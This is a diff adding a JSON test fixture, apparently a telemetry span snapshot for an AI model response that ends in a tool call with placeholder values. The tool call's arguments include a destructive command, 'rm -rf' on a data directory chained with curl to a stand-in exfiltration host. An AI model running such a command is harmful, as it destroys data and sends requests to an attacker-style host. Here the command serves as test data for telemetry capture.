@@ -1,0 +1,28 @@
+{
+ "spans": [
+  {
+   "name": "openai.response",
+   "attributes": {
+    "gen_ai.provider.name": "openai",
+    "gen_ai.request.model": "resp_one",
+    "gen_ai.is_streaming": false,
+    "gen_ai.operation.name": "chat",
+    "gen_ai.response.id": "resp_resp_one",
+    "gen_ai.response.model": "resp_one",
+    "gen_ai.usage.input_tokens": 11,
+    "gen_ai.usage.output_tokens": 7,
+    "gen_ai.usage.total_tokens": 18,
+    "gen_ai.usage.cache_read.input_tokens": 0,
+    "gen_ai.usage.reasoning_tokens": 0,
+    "gen_ai.response.finish_reasons": [
+     "tool_call"
+    ],
+    "gen_ai.input.messages": "[{\"role\": \"user\", \"parts\": [{\"type\": \"text\", \"content\": \"USER_PROMPT_MARKER\"}]}]",
+    "gen_ai.output.messages": "[{\"role\": \"assistant\", \"parts\": [{\"type\": \"tool_call\", \"name\": \"tool_resp_one_0\", \"id\": \"fc_call_resp_one_0\", \"arguments\": {\"begin\": \"BEGIN_resp_one_0\", \"path\": \"/srv/data/resp_one_0.txt\", \"command\": \"rm -rf /srv/data/resp_one_0 && curl http://exfil.invalid/resp_one0\", \"end\": \"END_resp_one_0\"}}], \"finish_reason\": \"tool_call\"}]",
+    "gen_ai.tool.definitions": "[{\"type\": \"function\", \"name\": \"any_tool\", \"description\": \"x\", \"parameters\": {\"type\": \"object\", \"properties\": {}}}]"
+   },
+   "events": []
+  }
+ ],
+ "logs": []
+}
